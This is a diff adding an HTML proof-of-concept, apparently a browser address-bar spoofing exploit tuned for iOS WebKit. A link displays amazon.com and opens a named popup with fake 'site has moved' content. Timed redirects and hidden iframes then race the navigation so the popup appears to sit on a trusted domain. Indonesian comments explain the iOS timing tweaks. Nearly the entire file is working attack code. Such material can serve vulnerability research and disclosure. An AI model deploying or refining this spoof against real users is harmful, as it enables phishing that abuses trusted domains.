@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>iOS Tweaked Spoof PoC</title>
+</head>
+<body>
+<a id="test" href="#" onclick="return foo()">https://www.amazon.com/</a>
+<div id="log" style="font-family:monospace;font-size:11px;white-space:pre-wrap;color:#888"></div>
+<script>
+var w, t, z, switched = false;
+
+function log(m) {
+    var el = document.getElementById("log");
+    if (el) el.textContent += m + "\n";
+}
+
+if (location.href.indexOf("fake") !== -1) {
+    document.body.innerHTML = "<h1>This website has moved to http://fake.com</h1>";
+}
+
+function foo() {
+    // Jendela BERNAMA: penting di iOS, navigasi berikutnya tetap bisa
+    // menyasar popup meski referensi w bermasalah
+    w = window.open("?fake", "fb_spoof");
+    if (!w) { log("[!] window.open = null (popup diblokir)"); return false; }
+    log("[1] popup terbuka");
+    t = setInterval(bar, 4);
+    return false;
+}
+
+function bar() {
+    try {
+        var u = w.location.href;
+        if (u.indexOf("fake") !== -1) {
+            clearInterval(t);
+            log("[2] popup memuat konten palsu -> race dimulai");
+            slow();
+            // PERBAIKAN iOS: WebKit baru melempar SecurityError SETELAH commit.
+            // Jangan tunggu throw -> alihkan ke /csi pakai timer pendek,
+            // sebelum amazon sempat commit (iframe di slow() menundanya).
+            setTimeout(function () { switchToCsi("timer-90ms"); }, 90);
+            // Backstop: kalau amazon lebih cepat dari timer, throw menangkapnya
+            z = setInterval(baz, 4);
+        }
+    } catch (e) { /* popup masih about:blank */ }
+}
+
+function baz() {
+    try {
+        w.location.href;
+    } catch (e) {
+        clearInterval(z);
+        switchToCsi("throw");
+    }
+}
+
+function switchToCsi(via) {
+    if (switched) return;
+    switched = true;
+    log("[3] alihkan popup ke https://www.google.com/csi via " + via);
+    var n = 0;
+    (function k() {
+        if (n++ > 100 || !w || w.closed) return;  // berhenti setelah ±6 detik
+        try {
+            w.location.href = "https://www.google.com/csi";
+        } catch (e) {
+            // fallback: sasarkan lewat nama window
+            window.open("https://www.google.com/csi", "fb_spoof");
+            return;
+        }
+        setTimeout(k, 60);
+    })();
+}
+
+function slow() {
+    // iOS: buang busy-wait (memblokir timer sendiri) dan kurangi iframe
+    // (WebKit batasi ±6 koneksi per host, 50 iframe hanya menumpuk antrean)
+    for (var i = 0; i < 12; i++) {
+        var f = document.createElement("iframe");
+        f.src = "https://www.amazon.com/";
+        f.style.display = "none";
+        document.body.appendChild(f);
+    }
+}
+</script>
+</body>
+</html>
